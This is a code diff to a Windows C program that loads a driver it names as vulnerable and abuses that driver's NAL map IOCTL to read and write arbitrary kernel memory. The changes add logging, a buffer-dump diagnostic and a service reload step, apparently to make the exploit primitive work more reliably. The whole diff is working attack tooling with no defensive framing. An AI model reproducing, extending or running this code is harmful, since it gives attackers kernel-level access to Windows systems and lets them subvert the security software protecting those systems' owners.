@@ -773,8 +773,12 @@ static BOOL NalKernelRead4(ULONG_PTR kernelVA, PULONG pValue)
     *(ULONG*)(buf + 0x08)     = 0x10;
     *(ULONG_PTR*)(buf + 0x18) = kernelVA;
     DWORD ret = 0;
-    if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, buf, 0x20, buf, 0x20, &ret, NULL))
+    BOOL ok = DeviceIoControl(g_hDev, IOCTL_NAL_MAP, buf, 0x20, buf, 0x20, &ret, NULL);
+    DWORD e = GetLastError();
+    if (!ok) {
+        if (g_PhysDbg) LogInfo(L"NalKRead4(%llX): FAIL err=%lu ret=%lu", (ULONG64)kernelVA, e, ret);
         return FALSE;
+    }
     if (pValue) *pValue = *(ULONG*)(buf + 0x10);
     return TRUE;
 }
@@ -795,13 +799,40 @@ static BOOL NalKernelWrite4(ULONG_PTR kernelVA, ULONG value)
 
 static BOOL NalTestKva(void)
 {
-    /* Test by reading KUSER_SHARED_DATA.NtMajorVersion (always 10 on Win10/11) */
+    g_PhysDbg = TRUE;
     ULONG ver = 0;
-    if (NalKernelRead4(0xFFFFF7800000026C, &ver) && ver == 10) {
+    BOOL ok = NalKernelRead4(0xFFFFF7800000026C, &ver);
+    LogInfo(L"NalTestKva: read=%s val=%u (expect 10)", ok?L"OK":L"FAIL", ver);
+    if (ok && ver == 10) {
         g_NalKvaSupport = TRUE;
         LogOk(L"NAL kernel VA read OK (NtMajorVersion=%u)", ver);
+        g_PhysDbg = FALSE;
         return TRUE;
     }
+    /* Diagnostic: dump full buffer after MAP test */
+    {
+        BYTE tb[0x38] = {0};
+        *(ULONG_PTR*)(tb + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(tb + 0x08)     = 0x28;
+        *(ULONG_PTR*)(tb + 0x20) = 0x1000;
+        *(ULONG*)(tb + 0x28)     = 0x1000;
+        DWORD r = 0;
+        BOOL m = DeviceIoControl(g_hDev, IOCTL_NAL_MAP, tb, 0x38, tb, 0x38, &r, NULL);
+        DWORD me = GetLastError();
+        LogInfo(L"NalDiag MAP: %s err=%lu", m?L"OK":L"FAIL", me);
+        LogInfo(L"  [00-0F]: %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X",
+            tb[0],tb[1],tb[2],tb[3],tb[4],tb[5],tb[6],tb[7],
+            tb[8],tb[9],tb[10],tb[11],tb[12],tb[13],tb[14],tb[15]);
+        LogInfo(L"  [10-1F]: %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X",
+            tb[16],tb[17],tb[18],tb[19],tb[20],tb[21],tb[22],tb[23],
+            tb[24],tb[25],tb[26],tb[27],tb[28],tb[29],tb[30],tb[31]);
+        LogInfo(L"  [20-2F]: %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X %02X%02X%02X%02X",
+            tb[32],tb[33],tb[34],tb[35],tb[36],tb[37],tb[38],tb[39],
+            tb[40],tb[41],tb[42],tb[43],tb[44],tb[45],tb[46],tb[47]);
+        LogInfo(L"  [30-37]: %02X%02X%02X%02X %02X%02X%02X%02X",
+            tb[48],tb[49],tb[50],tb[51],tb[52],tb[53],tb[54],tb[55]);
+    }
+    g_PhysDbg = FALSE;
     return FALSE;
 }
 
@@ -2031,6 +2062,7 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
     swprintf_s(fp,MAX_PATH,L"%s%s",basePath,fileName);
     if (GetFileAttributesW(fp)==INVALID_FILE_ATTRIBUTES) {
         LogFail(L"TryLoad(%s): file not found", svcName); return FALSE; }
+    SvcUnload(svcName);
     if (!SvcLoad(fp,svcName)) return FALSE;
     HANDLE h = CreateFileW(devName,GENERIC_READ|GENERIC_WRITE,0,NULL,OPEN_EXISTING,0,NULL);
     if (h==INVALID_HANDLE_VALUE && type == VULN_NAL) {
